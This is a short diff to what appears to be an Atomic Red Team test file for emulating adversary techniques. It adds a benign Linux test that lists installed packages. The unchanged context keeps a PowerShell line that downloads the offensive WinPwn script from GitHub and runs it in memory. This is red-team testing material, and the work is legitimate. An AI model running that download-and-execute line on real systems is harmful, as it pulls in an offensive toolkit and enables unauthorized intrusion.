@@ -68,3 +68,17 @@ atomic_tests:
       iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')
       powerSQL -noninteractive -consoleoutput
     name: powershell
+
+- name: List Installed Packages (Linux)
+  description: |
+    List software packages installed on the system using the native package manager (dpkg, rpm, or apk).
+    Adversaries may attempt to get a listing of software installed on the system to shape follow-on behaviors.
+    Upon execution, a list of installed package names and versions will be displayed.
+    Reference: https://attack.mitre.org/techniques/T1518/
+  supported_platforms:
+  - linux
+  executor:
+    name: sh
+    elevation_required: false
+    command: |
+      if command -v dpkg-query >/dev/null 2>&1; then dpkg-query -W -f='${Package} ${Version}\n'; elif command -v rpm >/dev/null 2>&1; then rpm -qa; elif command -v apk >/dev/null 2>&1; then apk info -v; else echo "No supported package manager found (dpkg, rpm, apk)"; exit 1; fi
